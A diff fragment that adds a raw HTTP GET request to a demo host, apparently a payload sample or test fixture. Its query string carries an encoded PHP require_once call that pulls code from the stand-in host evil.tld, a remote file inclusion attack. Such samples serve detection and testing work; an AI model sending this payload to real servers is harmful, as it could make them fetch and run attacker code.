@@ -1,0 +1,4 @@
+GET /a?q=require_once(%26%23x27;http://evil.tld/x.php%26%23x27;) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
